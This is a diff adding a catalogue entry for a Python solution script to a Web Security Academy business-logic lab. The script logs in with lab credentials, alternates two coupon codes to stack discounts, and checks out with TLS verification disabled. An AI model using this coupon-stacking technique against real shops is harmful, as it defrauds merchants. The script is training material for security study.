@@ -1,0 +1,19 @@
+id: wsa/business-logic-vulnerabilities/lab-04/business-logic-flaw-lab-04.py
+title: business-logic-flaw-lab-04.py
+category: Payloads
+tool: null
+vuln_class: Business Logic Vulnerabilities
+tags:
+- wsa
+- business-logic-vulnerabilities
+- python
+source_repo: Web-Security-Academy-Series
+source_path: business-logic-vulnerabilities/lab-04/business-logic-flaw-lab-04.py
+source_url: https://gitlab.com/LinuxUser255/Web-Security-Academy-Series/-/blob/main/business-logic-vulnerabilities/lab-04/business-logic-flaw-lab-04.py
+source_license: GPL-3.0-or-later
+upstream_hash: 6ac9269b2bd9ee46f2743200d2f772d576ca595a983368e81f36eab26e06d6de
+ingest_hash: 5d61b7f03bc9aebf36621f08a612f065af912aa77a646ae0a0bd610ce23392db
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: "# business-logic-flaw-lab-04.py\n\n```python\n#!/usr/bin/env python3\n\nimport requests\nimport sys\nimport urllib3\nfrom bs4 import BeautifulSoup\nimport re\n\nurllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)\n\nproxies = {'http': 'http://127.0.0.1:8080', 'https': 'http://127.0.0.1:8080'}\n\ndef get_csrf_token(s, url):\n    r = s.get(url, verify=False, proxies=proxies)\n    soup = BeautifulSoup(r.text, 'html.parser')\n    csrf = soup.find('input', {'name': 'csrf'})['value']\n    return csrf\n\n\ndef buy_item(s, url):\n\n    # Retrieve the CSRF token\n    login_url = url + \"/login\"\n    csrf_token = get_csrf_token(s, login_url)\n\n    # Login as user\n    print(\"(+) Loggin in as the wiener user...\")\n    data_login = {\"csrf\": csrf_token, \"username\": \"wiener\", \"password\": \"peter\"}\n    r = s.post(login_url, data=data_login, verify=False, proxies=proxies)\n    res = r.text\n    if \"Log out\" in res:\n        print(\"(+) Successfully logged in as the wiener user...\")\n\n        # Add item to cart\n        cart_url = url + \"/cart\"\n        data_cart = {\"productId\": \"1\", \"redir\": \"PRODUCT\", \"quantity\": \"1\"}\n        r = s.post(cart_url, data=data_cart, verify=False, proxies=proxies)\n\n        # Add coupons\n        coupon_url = url + \"/cart/coupon\"\n        for i in range(9):\n            if i % 2:\n                csrf_token = get_csrf_token(s, cart_url)\n                data_newcust5 = {\"csrf\": csrf_token, \"coupon\": \"NEWCUST5\"}\n                r = s.post(coupon_url, data=data_newcust5, verify=False, proxies=proxies)\n            else:\n                csrf_token = get_csrf_token(s, cart_url)\n                data_signup30 = {\"csrf\": csrf_token, \"coupon\": \"SIGNUP30\"}\n                r = s.post(coupon_url, data=data_signup30, verify=False, proxies=proxies)\n\n        # Checkout\n        checkout_url = url + \"/cart/checkout\"\n        csrf_token = get_csrf_token(s, cart_url)\n        data_checkout = {\"csrf\": csrf_token}\n        r = s.post(checkout_url, data=data_checkout, verify=False, proxies=proxies)\n        \n        # Check if we solved the lab\n        if \"Congratulations\" in r.text:\n            print(\"(+) Successfully exploited the business logic vulnerability.\")\n        else:\n            print(\"(-) Could not exploit the business logic vulnerability.\")\n            sys.exit(-1)\n    else:\n        print(\"(-) Could not login as the user.\")\n\n\ndef main():\n    if len(sys.argv) != 2:\n        print(\"(+) Usage: %s <url>\" % sys.argv[0])\n        print(\"(+) Example: %s www.example.com\" % sys.argv[0])\n        sys.exit(-1)\n    \n    s = requests.Session()\n    url =sys.argv[1]\n    buy_item(s, url)\n\nif __name__ == \"__main__\":\n    main()\n```"
